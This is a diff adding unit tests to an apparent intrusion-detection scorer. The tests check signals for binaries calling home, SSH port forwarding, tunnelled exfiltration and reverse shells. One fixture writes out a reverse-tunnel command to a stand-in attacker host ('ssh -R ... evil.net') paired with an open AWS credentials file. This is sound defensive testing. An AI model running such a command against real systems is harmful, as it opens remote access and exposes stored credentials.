@@ -54,6 +54,30 @@ class TestScoring(unittest.TestCase):
         f = detect.score_observation(_obs(rem_host="api.anthropic.com"))
         self.assertIn("ai_inference_dest", f["signals"])
 
+    def test_binary_calls_home(self):
+        # binary embeds the exact IP it is connected to -> strong signal
+        rep = {"signals": [], "detail": {"third_party_hosts": ["8.8.8.8"]}}
+        f = detect.score_observation(_obs(), binary_report=rep)
+        self.assertIn("binary_calls_home", f["signals"])
+
+    def test_embedded_host_not_connected_is_quiet(self):
+        rep = {"signals": [], "detail": {"third_party_hosts": ["99.99.99.99"]}}
+        f = detect.score_observation(_obs(rem_ip="8.8.8.8", open_files=[]),
+                                     binary_report=rep)
+        self.assertNotIn("binary_calls_home", f["signals"])
+
+    def test_tunnel_and_sensitive_correlates(self):
+        f = detect.score_observation(_obs(
+            comm="ssh", exe="/usr/bin/ssh",
+            cmdline="ssh -R 9000:localhost:22 evil.net",
+            open_files=["/home/u/.aws/credentials"]))
+        self.assertIn("ssh_port_forward", f["signals"])
+        self.assertIn("CORRELATION:tunneled_exfil", f["signals"])
+
+    def test_reverse_shell_signal(self):
+        f = detect.score_observation(_obs(reverse_shell_fd=True))
+        self.assertIn("reverse_shell_fds", f["signals"])
+
     def test_actionability(self):
         crit = {"severity": "critical"}
         low = {"severity": "low"}
